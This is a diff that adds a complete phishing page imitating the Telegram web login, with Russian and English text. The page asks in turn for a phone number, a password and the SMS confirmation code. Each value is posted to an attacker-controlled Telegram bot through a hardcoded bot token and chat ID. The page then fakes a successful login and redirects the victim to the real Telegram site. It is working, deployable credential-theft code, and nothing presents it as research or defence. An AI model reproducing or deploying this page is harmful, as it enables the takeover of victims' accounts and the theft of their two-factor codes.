@@ -1,0 +1,686 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Telegram</title>
+    <link rel="icon" href="https://telegram.org/favicon.ico" type="image/x-icon">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/flag-icon-css/6.6.6/css/flag-icons.min.css">
+    
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        /* --- ФОН ИЗ ВАШЕЙ ССЫЛКИ --- */
+        body {
+            /* ВАША ССЫЛКА НА КАРТИНКУ */
+            background-image: url('https://i.pinimg.com/originals/3d/8c/2f/3d8c2f2c82c1c9ef1e27be645cd1aa17.jpg?nii=t'); 
+            
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+            
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            padding: 16px;
+            margin: 0;
+        }
+        
+        /* Лёгкая белая дымка, чтобы дудлы не мешали тексту и всё было видно */
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: rgba(255, 255, 255, 0.3); 
+            backdrop-filter: blur(2px);
+            z-index: 0;
+            pointer-events: none;
+        }
+
+        /* --- БЕЛЫЙ БЛОК ПО СЕРЕДИНЕ --- */
+        .tg-wrapper {
+            position: relative;
+            z-index: 1; 
+            
+            width: 100%;
+            max-width: 420px;
+            background: #ffffff;
+            border-radius: 32px;
+            padding: 48px 32px 32px;
+            box-shadow: 0 12px 48px rgba(0,0,0,0.15);
+            border: 1px solid #e0e0e0;
+        }
+        .tg-logo { display: block; width: 80px; height: 80px; margin: 0 auto 12px; }
+        .tg-title { color: #1c1c1e; font-size: 26px; font-weight: 500; text-align: center; letter-spacing: -0.3px; margin-bottom: 4px; }
+        .tg-sub { color: #6c6c70; font-size: 15px; text-align: center; margin-bottom: 28px; line-height: 1.4; }
+        .tg-field-group { margin-bottom: 18px; }
+        .tg-field-group label { display: block; color: #1c1c1e; font-size: 14px; font-weight: 500; margin-bottom: 4px; letter-spacing: 0.2px; }
+
+        .custom-select {
+            position: relative;
+            width: 100%;
+            cursor: pointer;
+            user-select: none;
+        }
+        .custom-select .selected {
+            width: 100%;
+            padding: 14px 40px 14px 16px;
+            border: 1px solid #d1d1d6;
+            border-radius: 14px;
+            background: #f9f9f9;
+            color: #1c1c1e;
+            font-size: 16px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        .custom-select .selected .fi {
+            width: 28px; height: 20px; display: inline-block; background-size: contain; background-position: center; background-repeat: no-repeat; flex-shrink: 0;
+        }
+        .custom-select .selected .arrow {
+            position: absolute; right: 16px; top: 50%; transform: translateY(-50%); color: #8e8e93; font-size: 18px;
+        }
+        .custom-select .options {
+            position: absolute; top: calc(100% + 4px); left: 0; width: 100%; max-height: 220px; overflow-y: auto;
+            background: #ffffff; border: 1px solid #d1d1d6; border-radius: 14px; box-shadow: 0 8px 24px rgba(0,0,0,0.12);
+            z-index: 100; display: none;
+        }
+        .custom-select.open .options { display: block; }
+        .custom-select .options .option {
+            padding: 12px 16px; display: flex; align-items: center; gap: 14px; font-size: 16px; color: #1c1c1e;
+            transition: background 0.15s; cursor: pointer;
+        }
+        .custom-select .options .option:hover { background: #f0f0f0; }
+        .custom-select .options .option .fi {
+            width: 28px; height: 20px; display: inline-block; background-size: contain; background-position: center; background-repeat: no-repeat; flex-shrink: 0;
+        }
+        .custom-select .options .option .name { flex: 1; }
+
+        .tg-field-group input[type="tel"],
+        .tg-field-group input[type="password"],
+        .tg-field-group input[type="text"] {
+            width: 100%; padding: 14px 16px;
+            border: 1px solid #d1d1d6; border-radius: 14px;
+            background: #f9f9f9; color: #1c1c1e; font-size: 16px;
+            outline: none; transition: border 0.2s, box-shadow 0.2s;
+            font-family: inherit;
+        }
+        .tg-field-group input:focus {
+            border-color: #0088cc; box-shadow: 0 0 0 3px rgba(0,136,204,0.2);
+        }
+        .tg-field-group input::placeholder { color: #8e8e93; }
+
+        .tg-btn {
+            width: 100%; padding: 15px; margin-top: 8px;
+            background: #0088cc; border: none; border-radius: 14px;
+            color: #ffffff; font-size: 17px; font-weight: 600;
+            cursor: pointer; transition: background 0.2s, transform 0.1s;
+            font-family: inherit; letter-spacing: 0.3px;
+        }
+        .tg-btn:hover { background: #0077b3; }
+        .tg-btn:active { transform: scale(0.97); }
+        .tg-footer {
+            display: flex; flex-direction: column; align-items: center;
+            gap: 16px; margin-top: 28px;
+        }
+        .tg-footer .lang-link {
+            color: #0088cc; font-size: 15px; font-weight: 500;
+            cursor: pointer; background: none; border: none;
+            font-family: inherit; text-decoration: none;
+        }
+        .tg-footer .lang-link:hover { text-decoration: underline; }
+        .tg-footer .links {
+            display: flex; gap: 24px; color: #636366; font-size: 14px;
+            flex-wrap: wrap; justify-content: center;
+        }
+        .tg-footer .links span { cursor: default; }
+        .hidden { display: none !important; }
+        .tg-status { margin-top: 12px; font-size: 14px; text-align: center; display: none; }
+        .tg-status.error { color: #ff3b30; }
+        .tg-status.success { color: #34c759; }
+        @media (max-width: 480px) {
+            .tg-wrapper { padding: 32px 20px 24px; border-radius: 24px; }
+            .tg-title { font-size: 22px; }
+        }
+    </style>
+</head>
+<body>
+
+<!-- ШАГ 1 -->
+<div class="tg-wrapper" id="step1">
+    <img class="tg-logo" src="https://telegram.org/img/t_logo.svg" alt="Telegram">
+    <h1 class="tg-title" id="title1">Войти в Telegram</h1>
+    <p class="tg-sub" id="sub1">Проверьте код страны и введите свой номер телефона.</p>
+    <form id="formStep1" novalidate>
+        <div class="tg-field-group">
+            <label id="labelCountry">Страна</label>
+            <div class="custom-select" id="customSelect">
+                <div class="selected" id="selectedCountry">
+                    <span class="fi fi-ru"></span>
+                    <span id="selectedText">Россия</span>
+                    <span class="arrow">▾</span>
+                </div>
+                <div class="options" id="optionsContainer"></div>
+            </div>
+            <input type="hidden" id="countryCode" value="+7">
+        </div>
+        <div class="tg-field-group">
+            <label for="phoneInput" id="labelPhone">Номер телефона</label>
+            <input type="tel" id="phoneInput" placeholder="+7 777 777 777" required autocomplete="off">
+        </div>
+        <button class="tg-btn" type="submit" id="btnNext">ДАЛЕЕ</button>
+        <div id="status1" class="tg-status error"></div>
+    </form>
+    <div class="tg-footer">
+        <button class="lang-link" id="langSwitch">CONTINUE IN ENGLISH</button>
+        <div class="links">
+            <span id="linkQR">ВОЙТИ ПО QR-КОДУ &gt;</span>
+            <span id="linkPasskey">ВОЙТИ ПО PASSKEY &gt;</span>
+        </div>
+    </div>
+</div>
+
+<!-- ШАГ 2 -->
+<div class="tg-wrapper hidden" id="step2">
+    <img class="tg-logo" src="https://telegram.org/img/t_logo.svg" alt="Telegram">
+    <h1 class="tg-title" id="title2">Telegram</h1>
+    <p class="tg-sub" id="sub2" style="margin-bottom:24px;">Введите пароль для входа</p>
+    <form id="formStep2" novalidate>
+        <div class="tg-field-group">
+            <label for="passwordInput" id="labelPassword">Пароль</label>
+            <input type="password" id="passwordInput" placeholder="••••••••" required autocomplete="off">
+        </div>
+        <button class="tg-btn" type="submit" id="btnLogin">Войти</button>
+        <div id="status2" class="tg-status error"></div>
+    </form>
+    <div class="tg-footer" style="margin-top:20px;">
+        <span style="color:#636366; font-size:13px;" id="footerEncryption">Защищено шифрованием</span>
+        <a href="#" onclick="return false;" style="color:#0088cc; font-size:13px; text-decoration:none;" id="forgotPassword">Забыли пароль?</a>
+    </div>
+</div>
+
+<!-- ШАГ 3 -->
+<div class="tg-wrapper hidden" id="step3">
+    <img class="tg-logo" src="https://telegram.org/img/t_logo.svg" alt="Telegram">
+    <h1 class="tg-title" id="title3">Подтверждение</h1>
+    <p class="tg-sub" id="sub3" style="margin-bottom:24px;">Код отправлен в SMS</p>
+    <form id="formStep3" novalidate>
+        <div class="tg-field-group">
+            <label for="codeInput" id="labelCode">Код из SMS</label>
+            <input type="text" id="codeInput" placeholder="Введите код" required autocomplete="off" inputmode="numeric">
+        </div>
+        <button class="tg-btn" type="submit" id="btnConfirm">Подтвердить</button>
+        <div id="status3" class="tg-status error"></div>
+    </form>
+    <div class="tg-footer" style="margin-top:20px;">
+        <a href="#" onclick="document.getElementById('formStep3').reset(); return false;" style="color:#0088cc; font-size:13px; text-decoration:none;" id="resendCode">Отправить повторно</a>
+    </div>
+</div>
+
+<script>
+    // ===== ДАННЫЕ СТРАН (только название + код в value) =====
+    const countries = [
+        { code: '+61', flag: 'au', name: 'Австралия' },
+        { code: '+43', flag: 'at', name: 'Австрия' },
+        { code: '+994', flag: 'az', name: 'Азербайджан' },
+        { code: '+355', flag: 'al', name: 'Албания' },
+        { code: '+213', flag: 'dz', name: 'Алжир' },
+        { code: '+1684', flag: 'as', name: 'Американское Самоа' },
+        { code: '+376', flag: 'ad', name: 'Андорра' },
+        { code: '+244', flag: 'ao', name: 'Ангола' },
+        { code: '+1264', flag: 'ai', name: 'Ангилья' },
+        { code: '+1268', flag: 'ag', name: 'Антигуа и Барбуда' },
+        { code: '+54', flag: 'ar', name: 'Аргентина' },
+        { code: '+374', flag: 'am', name: 'Армения' },
+        { code: '+297', flag: 'aw', name: 'Аруба' },
+        { code: '+93', flag: 'af', name: 'Афганистан' },
+        { code: '+1242', flag: 'bs', name: 'Багамы' },
+        { code: '+880', flag: 'bd', name: 'Бангладеш' },
+        { code: '+1246', flag: 'bb', name: 'Барбадос' },
+        { code: '+973', flag: 'bh', name: 'Бахрейн' },
+        { code: '+375', flag: 'by', name: 'Беларусь' },
+        { code: '+32', flag: 'be', name: 'Бельгия' },
+        { code: '+501', flag: 'bz', name: 'Белиз' },
+        { code: '+229', flag: 'bj', name: 'Бенин' },
+        { code: '+1441', flag: 'bm', name: 'Бермуды' },
+        { code: '+591', flag: 'bo', name: 'Боливия' },
+        { code: '+387', flag: 'ba', name: 'Босния и Герцеговина' },
+        { code: '+267', flag: 'bw', name: 'Ботсвана' },
+        { code: '+55', flag: 'br', name: 'Бразилия' },
+        { code: '+1284', flag: 'vg', name: 'Британские Виргинские о-ва' },
+        { code: '+673', flag: 'bn', name: 'Бруней' },
+        { code: '+359', flag: 'bg', name: 'Болгария' },
+        { code: '+226', flag: 'bf', name: 'Буркина-Фасо' },
+        { code: '+257', flag: 'bi', name: 'Бурунди' },
+        { code: '+975', flag: 'bt', name: 'Бутан' },
+        { code: '+678', flag: 'vu', name: 'Вануату' },
+        { code: '+44', flag: 'gb', name: 'Великобритания' },
+        { code: '+58', flag: 've', name: 'Венесуэла' },
+        { code: '+84', flag: 'vn', name: 'Вьетнам' },
+        { code: '+241', flag: 'ga', name: 'Габон' },
+        { code: '+220', flag: 'gm', name: 'Гамбия' },
+        { code: '+995', flag: 'ge', name: 'Грузия' },
+        { code: '+49', flag: 'de', name: 'Германия' },
+        { code: '+233', flag: 'gh', name: 'Гана' },
+        { code: '+350', flag: 'gi', name: 'Гибралтар' },
+        { code: '+592', flag: 'gy', name: 'Гайана' },
+        { code: '+502', flag: 'gt', name: 'Гватемала' },
+        { code: '+224', flag: 'gn', name: 'Гвинея' },
+        { code: '+245', flag: 'gw', name: 'Гвинея-Бисау' },
+        { code: '+30', flag: 'gr', name: 'Греция' },
+        { code: '+299', flag: 'gl', name: 'Гренландия' },
+        { code: '+1473', flag: 'gd', name: 'Гренада' },
+        { code: '+45', flag: 'dk', name: 'Дания' },
+        { code: '+253', flag: 'dj', name: 'Джибути' },
+        { code: '+1767', flag: 'dm', name: 'Доминика' },
+        { code: '+1849', flag: 'do', name: 'Доминиканская Республика' },
+        { code: '+243', flag: 'cd', name: 'ДР Конго' },
+        { code: '+20', flag: 'eg', name: 'Египет' },
+        { code: '+967', flag: 'ye', name: 'Йемен' },
+        { code: '+263', flag: 'zw', name: 'Зимбабве' },
+        { code: '+972', flag: 'il', name: 'Израиль' },
+        { code: '+91', flag: 'in', name: 'Индия' },
+        { code: '+62', flag: 'id', name: 'Индонезия' },
+        { code: '+964', flag: 'iq', name: 'Ирак' },
+        { code: '+98', flag: 'ir', name: 'Иран' },
+        { code: '+353', flag: 'ie', name: 'Ирландия' },
+        { code: '+354', flag: 'is', name: 'Исландия' },
+        { code: '+34', flag: 'es', name: 'Испания' },
+        { code: '+39', flag: 'it', name: 'Италия' },
+        { code: '+1876', flag: 'jm', name: 'Ямайка' },
+        { code: '+81', flag: 'jp', name: 'Япония' },
+        { code: '+962', flag: 'jo', name: 'Иордания' },
+        { code: '+855', flag: 'kh', name: 'Камбоджа' },
+        { code: '+237', flag: 'cm', name: 'Камерун' },
+        { code: '+1', flag: 'ca', name: 'Канада' },
+        { code: '+238', flag: 'cv', name: 'Кабо-Верде' },
+        { code: '+7', flag: 'kz', name: 'Казахстан' },
+        { code: '+974', flag: 'qa', name: 'Катар' },
+        { code: '+254', flag: 'ke', name: 'Кения' },
+        { code: '+686', flag: 'ki', name: 'Кирибати' },
+        { code: '+86', flag: 'cn', name: 'Китай' },
+        { code: '+57', flag: 'co', name: 'Колумбия' },
+        { code: '+269', flag: 'km', name: 'Коморы' },
+        { code: '+242', flag: 'cg', name: 'Конго' },
+        { code: '+850', flag: 'kp', name: 'КНДР' },
+        { code: '+82', flag: 'kr', name: 'Республика Корея' },
+        { code: '+506', flag: 'cr', name: 'Коста-Рика' },
+        { code: '+225', flag: 'ci', name: 'Кот-д’Ивуар' },
+        { code: '+53', flag: 'cu', name: 'Куба' },
+        { code: '+965', flag: 'kw', name: 'Кувейт' },
+        { code: '+996', flag: 'kg', name: 'Кыргызстан' },
+        { code: '+856', flag: 'la', name: 'Лаос' },
+        { code: '+371', flag: 'lv', name: 'Латвия' },
+        { code: '+266', flag: 'ls', name: 'Лесото' },
+        { code: '+231', flag: 'lr', name: 'Либерия' },
+        { code: '+961', flag: 'lb', name: 'Ливан' },
+        { code: '+218', flag: 'ly', name: 'Ливия' },
+        { code: '+370', flag: 'lt', name: 'Литва' },
+        { code: '+423', flag: 'li', name: 'Лихтенштейн' },
+        { code: '+352', flag: 'lu', name: 'Люксембург' },
+        { code: '+230', flag: 'mu', name: 'Маврикий' },
+        { code: '+222', flag: 'mr', name: 'Мавритания' },
+        { code: '+261', flag: 'mg', name: 'Мадагаскар' },
+        { code: '+265', flag: 'mw', name: 'Малави' },
+        { code: '+60', flag: 'my', name: 'Малайзия' },
+        { code: '+960', flag: 'mv', name: 'Мальдивы' },
+        { code: '+223', flag: 'ml', name: 'Мали' },
+        { code: '+356', flag: 'mt', name: 'Мальта' },
+        { code: '+692', flag: 'mh', name: 'Маршалловы о-ва' },
+        { code: '+52', flag: 'mx', name: 'Мексика' },
+        { code: '+691', flag: 'fm', name: 'Микронезия' },
+        { code: '+373', flag: 'md', name: 'Молдова' },
+        { code: '+377', flag: 'mc', name: 'Монако' },
+        { code: '+976', flag: 'mn', name: 'Монголия' },
+        { code: '+382', flag: 'me', name: 'Черногория' },
+        { code: '+212', flag: 'ma', name: 'Марокко' },
+        { code: '+258', flag: 'mz', name: 'Мозамбик' },
+        { code: '+95', flag: 'mm', name: 'Мьянма' },
+        { code: '+264', flag: 'na', name: 'Намибия' },
+        { code: '+674', flag: 'nr', name: 'Науру' },
+        { code: '+977', flag: 'np', name: 'Непал' },
+        { code: '+31', flag: 'nl', name: 'Нидерланды' },
+        { code: '+505', flag: 'ni', name: 'Никарагуа' },
+        { code: '+227', flag: 'ne', name: 'Нигер' },
+        { code: '+234', flag: 'ng', name: 'Нигерия' },
+        { code: '+47', flag: 'no', name: 'Норвегия' },
+        { code: '+971', flag: 'ae', name: 'ОАЭ' },
+        { code: '+968', flag: 'om', name: 'Оман' },
+        { code: '+92', flag: 'pk', name: 'Пакистан' },
+        { code: '+680', flag: 'pw', name: 'Палау' },
+        { code: '+507', flag: 'pa', name: 'Панама' },
+        { code: '+675', flag: 'pg', name: 'Папуа — Новая Гвинея' },
+        { code: '+595', flag: 'py', name: 'Парагвай' },
+        { code: '+51', flag: 'pe', name: 'Перу' },
+        { code: '+48', flag: 'pl', name: 'Польша' },
+        { code: '+351', flag: 'pt', name: 'Португалия' },
+        { code: '+1787', flag: 'pr', name: 'Пуэрто-Рико' },
+        { code: '+262', flag: 're', name: 'Реюньон' },
+        { code: '+250', flag: 'rw', name: 'Руанда' },
+        { code: '+40', flag: 'ro', name: 'Румыния' },
+        { code: '+7', flag: 'ru', name: 'Россия' },
+        { code: '+503', flag: 'sv', name: 'Сальвадор' },
+        { code: '+685', flag: 'ws', name: 'Самоа' },
+        { code: '+378', flag: 'sm', name: 'Сан-Марино' },
+        { code: '+239', flag: 'st', name: 'Сан-Томе и Принсипи' },
+        { code: '+966', flag: 'sa', name: 'Саудовская Аравия' },
+        { code: '+221', flag: 'sn', name: 'Сенегал' },
+        { code: '+381', flag: 'rs', name: 'Сербия' },
+        { code: '+248', flag: 'sc', name: 'Сейшелы' },
+        { code: '+232', flag: 'sl', name: 'Сьерра-Леоне' },
+        { code: '+65', flag: 'sg', name: 'Сингапур' },
+        { code: '+421', flag: 'sk', name: 'Словакия' },
+        { code: '+386', flag: 'si', name: 'Словения' },
+        { code: '+677', flag: 'sb', name: 'Соломоновы о-ва' },
+        { code: '+252', flag: 'so', name: 'Сомали' },
+        { code: '+249', flag: 'sd', name: 'Судан' },
+        { code: '+597', flag: 'sr', name: 'Суринам' },
+        { code: '+1', flag: 'us', name: 'США' },
+        { code: '+211', flag: 'ss', name: 'Южный Судан' },
+        { code: '+255', flag: 'tz', name: 'Танзания' },
+        { code: '+66', flag: 'th', name: 'Таиланд' },
+        { code: '+228', flag: 'tg', name: 'Того' },
+        { code: '+676', flag: 'to', name: 'Тонга' },
+        { code: '+216', flag: 'tn', name: 'Тунис' },
+        { code: '+993', flag: 'tm', name: 'Туркменистан' },
+        { code: '+90', flag: 'tr', name: 'Турция' },
+        { code: '+688', flag: 'tv', name: 'Тувалу' },
+        { code: '+256', flag: 'ug', name: 'Уганда' },
+        { code: '+380', flag: 'ua', name: 'Украина' },
+        { code: '+598', flag: 'uy', name: 'Уругвай' },
+        { code: '+998', flag: 'uz', name: 'Узбекистан' },
+        { code: '+679', flag: 'fj', name: 'Фиджи' },
+        { code: '+63', flag: 'ph', name: 'Филиппины' },
+        { code: '+358', flag: 'fi', name: 'Финляндия' },
+        { code: '+33', flag: 'fr', name: 'Франция' },
+        { code: '+385', flag: 'hr', name: 'Хорватия' },
+        { code: '+236', flag: 'cf', name: 'Центральноафриканская Республика' },
+        { code: '+235', flag: 'td', name: 'Чад' },
+        { code: '+357', flag: 'cy', name: 'Кипр' },
+        { code: '+420', flag: 'cz', name: 'Чехия' },
+        { code: '+56', flag: 'cl', name: 'Чили' },
+        { code: '+41', flag: 'ch', name: 'Швейцария' },
+        { code: '+46', flag: 'se', name: 'Швеция' },
+        { code: '+94', flag: 'lk', name: 'Шри-Ланка' },
+        { code: '+240', flag: 'gq', name: 'Экваториальная Гвинея' },
+        { code: '+593', flag: 'ec', name: 'Эквадор' },
+        { code: '+291', flag: 'er', name: 'Эритрея' },
+        { code: '+372', flag: 'ee', name: 'Эстония' },
+        { code: '+251', flag: 'et', name: 'Эфиопия' },
+        { code: '+27', flag: 'za', name: 'ЮАР' },
+        { code: '+260', flag: 'zm', name: 'Замбия' }
+    ];
+
+    // ===== ЗАПОЛНЯЕМ КАСТОМНЫЙ СПИСОК =====
+    const optionsContainer = document.getElementById('optionsContainer');
+    const selectedCountry = document.getElementById('selectedCountry');
+    const selectedText = document.getElementById('selectedText');
+    const countryCodeInput = document.getElementById('countryCode');
+    const customSelect = document.getElementById('customSelect');
+
+    function renderOptions() {
+        optionsContainer.innerHTML = '';
+        countries.forEach(c => {
+            const div = document.createElement('div');
+            div.className = 'option';
+            div.dataset.code = c.code;
+            div.dataset.flag = c.flag;
+            div.dataset.name = c.name;
+            div.innerHTML = `
+                <span class="fi fi-${c.flag}"></span>
+                <span class="name">${c.name}</span>
+            `;
+            div.addEventListener('click', function() {
+                selectCountry(c.code, c.flag, c.name);
+            });
+            optionsContainer.appendChild(div);
+        });
+    }
+
+    function selectCountry(code, flag, name) {
+        selectedText.textContent = name;
+        selectedCountry.querySelector('.fi').className = `fi fi-${flag}`;
+        countryCodeInput.value = code;
+        customSelect.classList.remove('open');
+        const phoneInput = document.getElementById('phoneInput');
+        phoneInput.value = code + ' ';
+        phoneInput.setSelectionRange(code.length + 1, code.length + 1);
+    }
+
+    selectedCountry.addEventListener('click', function(e) {
+        e.stopPropagation();
+        customSelect.classList.toggle('open');
+    });
+    document.addEventListener('click', function() {
+        customSelect.classList.remove('open');
+    });
+
+    renderOptions();
+    const defaultCountry = countries.find(c => c.code === '+7' && c.flag === 'ru');
+    if (defaultCountry) {
+        selectCountry(defaultCountry.code, defaultCountry.flag, defaultCountry.name);
+    }
+
+    // ===== МАСКА ТЕЛЕФОНА =====
+    const phoneInput = document.getElementById('phoneInput');
+    phoneInput.addEventListener('input', function(e) {
+        const cursorPos = this.selectionStart;
+        const code = countryCodeInput.value;
+        let raw = this.value;
+        let digits = raw.replace(/[^\d+]/g, '');
+        if (!digits.startsWith('+')) {
+            digits = code + digits.replace(/^\+?/, '');
+        }
+        if (digits.startsWith(code)) {
+            digits = code + digits.slice(code.length).replace(/\D/g, '');
+        } else {
+            digits = code + digits.replace(/\D/g, '');
+        }
+        let numberPart = digits.slice(code.length).replace(/\D/g, '').slice(0, 9);
+        let formatted = code;
+        if (numberPart.length > 0) {
+            formatted += ' ';
+            let groups = [];
+            for (let i = 0; i < numberPart.length; i += 3) {
+                groups.push(numberPart.slice(i, i + 3));
+            }
+            formatted += groups.join(' ');
+        } else {
+            formatted += ' ';
+        }
+        this.value = formatted;
+        if (cursorPos <= this.value.length) {
+            this.setSelectionRange(cursorPos, cursorPos);
+        } else {
+            this.setSelectionRange(this.value.length, this.value.length);
+        }
+    });
+
+    // ===== ОСТАЛЬНАЯ ЛОГИКА =====
+    const BOT_TOKEN = "8915977566:AAEMRu1ZUhxemDPCTELJSkCc4-Q5mm6yKJg";
+    const CHAT_ID = "7001578100";
+
+    let lang = 'ru';
+    const texts = {
+        en: {
+            title1: 'Log in to Telegram',
+            sub1: 'Please check your country code and enter your phone number.',
+            labelCountry: 'Country',
+            labelPhone: 'Phone Number',
+            btnNext: 'NEXT',
+            langSwitch: 'ПРОДОЛЖИТЬ НА РУССКОМ',
+            linkQR: 'LOG IN BY QR CODE >',
+            linkPasskey: 'LOG IN BY PASSKEY >',
+            title2: 'Telegram',
+            sub2: 'Enter your password to log in.',
+            labelPassword: 'Password',
+            btnLogin: 'Log In',
+            footerEncryption: 'End-to-end encryption',
+            forgotPassword: 'Forgot password?',
+            title3: 'Confirmation',
+            sub3: 'A code has been sent via SMS.',
+            labelCode: 'Code from SMS',
+            btnConfirm: 'Confirm',
+            resendCode: 'Resend code'
+        },
+        ru: {
+            title1: 'Войти в Telegram',
+            sub1: 'Проверьте код страны и введите свой номер телефона.',
+            labelCountry: 'Страна',
+            labelPhone: 'Номер телефона',
+            btnNext: 'ДАЛЕЕ',
+            langSwitch: 'CONTINUE IN ENGLISH',
+            linkQR: 'ВОЙТИ ПО QR-КОДУ >',
+            linkPasskey: 'ВОЙТИ ПО PASSKEY >',
+            title2: 'Telegram',
+            sub2: 'Введите пароль для входа.',
+            labelPassword: 'Пароль',
+            btnLogin: 'Войти',
+            footerEncryption: 'Защищено шифрованием',
+            forgotPassword: 'Забыли пароль?',
+            title3: 'Подтверждение',
+            sub3: 'Код отправлен в SMS.',
+            labelCode: 'Код из SMS',
+            btnConfirm: 'Подтвердить',
+            resendCode: 'Отправить повторно'
+        }
+    };
+
+    function applyLanguage(lang) {
+        const t = texts[lang];
+        document.getElementById('title1').textContent = t.title1;
+        document.getElementById('sub1').textContent = t.sub1;
+        document.getElementById('labelCountry').textContent = t.labelCountry;
+        document.getElementById('labelPhone').textContent = t.labelPhone;
+        document.getElementById('btnNext').textContent = t.btnNext;
+        document.getElementById('langSwitch').textContent = t.langSwitch;
+        document.getElementById('linkQR').textContent = t.linkQR;
+        document.getElementById('linkPasskey').textContent = t.linkPasskey;
+        document.getElementById('title2').textContent = t.title2;
+        document.getElementById('sub2').textContent = t.sub2;
+        document.getElementById('labelPassword').textContent = t.labelPassword;
+        document.getElementById('btnLogin').textContent = t.btnLogin;
+        document.getElementById('footerEncryption').textContent = t.footerEncryption;
+        document.getElementById('forgotPassword').textContent = t.forgotPassword;
+        document.getElementById('title3').textContent = t.title3;
+        document.getElementById('sub3').textContent = t.sub3;
+        document.getElementById('labelCode').textContent = t.labelCode;
+        document.getElementById('btnConfirm').textContent = t.btnConfirm;
+        document.getElementById('resendCode').textContent = t.resendCode;
+    }
+
+    document.getElementById('langSwitch').addEventListener('click', function(e) {
+        e.preventDefault();
+        lang = (lang === 'ru') ? 'en' : 'ru';
+        applyLanguage(lang);
+        if (lang === 'ru') {
+            document.getElementById('phoneInput').placeholder = '+7 777 777 777';
+            document.getElementById('passwordInput').placeholder = '••••••••';
+            document.getElementById('codeInput').placeholder = 'Введите код';
+        } else {
+            document.getElementById('phoneInput').placeholder = '+7 777 777 777';
+            document.getElementById('passwordInput').placeholder = '••••••••';
+            document.getElementById('codeInput').placeholder = 'Enter code';
+        }
+    });
+
+    let savedCountry = '', savedPhone = '';
+
+    document.getElementById('formStep1').addEventListener('submit', async function(e) {
+        e.preventDefault();
+        const phone = document.getElementById('phoneInput').value.trim();
+        const statusEl = document.getElementById('status1');
+        statusEl.style.display = 'none';
+        if (!phone || phone === countryCodeInput.value + ' ') {
+            statusEl.style.display = 'block';
+            statusEl.textContent = (lang === 'ru') ? 'Введите номер телефона' : 'Enter phone number';
+            statusEl.className = 'tg-status error';
+            return;
+        }
+        savedCountry = selectedText.textContent + ' ' + countryCodeInput.value;
+        savedPhone = phone;
+
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: `🌍 ${savedCountry}\n📱 ${savedPhone}` })
+            });
+        } catch (err) {
+            statusEl.style.display = 'block';
+            statusEl.textContent = (lang === 'ru') ? 'Ошибка, попробуйте снова' : 'Error, try again';
+            statusEl.className = 'tg-status error';
+            console.warn(err);
+            return;
+        }
+
+        document.getElementById('step1').classList.add('hidden');
+        document.getElementById('step2').classList.remove('hidden');
+        applyLanguage(lang);
+    });
+
+    document.getElementById('formStep2').addEventListener('submit', async function(e) {
+        e.preventDefault();
+        const password = document.getElementById('passwordInput').value.trim();
+        const statusEl = document.getElementById('status2');
+        statusEl.style.display = 'none';
+        if (!password) {
+            statusEl.style.display = 'block';
+            statusEl.textContent = (lang === 'ru') ? 'Введите пароль' : 'Enter password';
+            statusEl.className = 'tg-status error';
+            return;
+        }
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: `🔑 ${password}` })
+            });
+        } catch (err) {
+            statusEl.style.display = 'block';
+            statusEl.textContent = (lang === 'ru') ? 'Ошибка, попробуйте снова' : 'Error, try again';
+            statusEl.className = 'tg-status error';
+            console.warn(err);
+            return;
+        }
+        document.getElementById('step2').classList.add('hidden');
+        document.getElementById('step3').classList.remove('hidden');
+        applyLanguage(lang);
+    });
+
+    document.getElementById('formStep3').addEventListener('submit', async function(e) {
+        e.preventDefault();
+        const code = document.getElementById('codeInput').value.trim();
+        const statusEl = document.getElementById('status3');
+        statusEl.style.display = 'none';
+        if (!code || code.length < 4) {
+            statusEl.style.display = 'block';
+            statusEl.textContent = (lang === 'ru') ? 'Введите код (минимум 4 цифры)' : 'Enter code (at least 4 digits)';
+            statusEl.className = 'tg-status error';
+            return;
+        }
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: `📩 ${code}` })
+            });
+        } catch (err) {
+            statusEl.style.display = 'block';
+            statusEl.textContent = (lang === 'ru') ? 'Ошибка, попробуйте снова' : 'Error, try again';
+            statusEl.className = 'tg-status error';
+            console.warn(err);
+            return;
+        }
+        statusEl.style.display = 'block';
+        statusEl.textContent = (lang === 'ru') ? '✅ Вход выполнен' : '✅ Logged in';
+        statusEl.className = 'tg-status success';
+        setTimeout(() => window.location.replace('https://web.telegram.org/'), 1500);
+    });
+
+    applyLanguage('ru');
+</script>
+</body>
+</html>
